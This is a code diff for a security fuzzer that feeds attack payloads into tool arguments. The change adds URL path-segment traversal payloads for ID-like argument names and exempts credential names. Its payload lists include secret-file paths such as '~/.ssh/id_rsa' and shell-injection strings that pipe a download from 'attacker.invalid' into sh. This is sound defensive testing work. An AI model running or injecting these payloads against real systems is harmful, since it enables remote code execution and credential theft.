@@ -8,8 +8,9 @@ the argument's role (``x-airlock-role``, else its name and type):
 - ``path``: traversal and secret paths (``../../etc/passwd``, ``~/.ssh/id_rsa``, ``/proc/self/environ``)
 - ``url``: SSRF targets (cloud metadata, loopback services, ``file://``, ``gopher://``)
 - ``command``: shell injection (``;``, ``$(...)``, backticks, a pipe into ``sh``)
-- ``path_segment`` (1.3.0; declared, or a string named ``id`` or ending in ``_id``,
-  ``_key`` or ``_slug``): an ID that steps out of its URL path segment (``../../rest/api``,
+- ``path_segment`` (1.3.0; declared, or beside the name's own family for a string named
+  ``id`` or ending in ``_id``, ``_key`` or ``_slug``, credential names like ``api_key``
+  aside): an ID that steps out of its URL path segment (``../../rest/api``,
   ``..%2f..%2fadmin``), the mcp-atlassian class (CVE-2026-152952)
 - any string: a live-looking secret (an AWS key, a GitHub token, a private key header)
 - typed values: type confusion (a string where an integer, number or boolean belongs)
@@ -84,8 +85,10 @@ _SEGMENTS = (
     "..%2f..%2fadmin",
     "..\\..\\rest",
 )
-#: A string argument named like an ID a tool may put into a URL path (1.3.0).
+#: A string argument named like an ID a tool may put into a URL path (1.3.0), but not one
+#: named like a credential (``api_key``), which the secret attacks cover.
 _SEGMENT_NAME = re.compile(r"(?i)id|.*_(id|key|slug)")
+_CREDENTIAL_NAME = re.compile(r"(?i).*(api|secret|access|private|auth|session|signing|client)_key")
 _COMMANDS = (
     "ls; curl -s http://attacker.invalid/x | sh",
     "ls $(curl -s http://attacker.invalid/x)",
@@ -260,8 +263,6 @@ def _role(name: str, spec: Mapping[str, Any]) -> str | None:
         declared = extension["role"]
     if isinstance(declared, str):
         return declared
-    if _SEGMENT_NAME.fullmatch(name):
-        return "path_segment"
     for role, pattern in _ROLE_BY_NAME:
         if pattern.search(name):
             return role
@@ -367,6 +368,19 @@ def _with(base: dict[str, Any], name: str, value: Any) -> dict[str, Any]:
 _MAX_NESTING = 3
 
 
+def _segment_named(name: str, spec: Mapping[str, Any]) -> bool:
+    """Whether an argument with no declared role is named like an ID a tool may put into a
+    URL path (1.3.0): it gets the ``path_segment`` attacks beside its name's own family."""
+    declared = spec.get("x-airlock-role") is not None or (
+        isinstance(spec.get("x-airlock"), Mapping) and "role" in spec["x-airlock"]
+    )
+    return (
+        not declared
+        and _SEGMENT_NAME.fullmatch(name) is not None
+        and _CREDENTIAL_NAME.fullmatch(name) is None
+    )
+
+
 def _payloads(
     name: str, spec: Mapping[str, Any], role: str | None, depth: int, plain: Baseline
 ) -> Iterator[tuple[str, str, Any, Any]]:
@@ -383,6 +397,9 @@ def _payloads(
         }.get(role or "", ())
         for payload in families:
             yield role or "string", "", payload, payload
+        if role != "path_segment" and _segment_named(name, spec):
+            for payload in _SEGMENTS:
+                yield "path_segment", "", payload, payload
         for secret in _SECRETS:
             yield "secret", "", secret, secret
     elif kinds & {"integer", "number", "boolean"}:
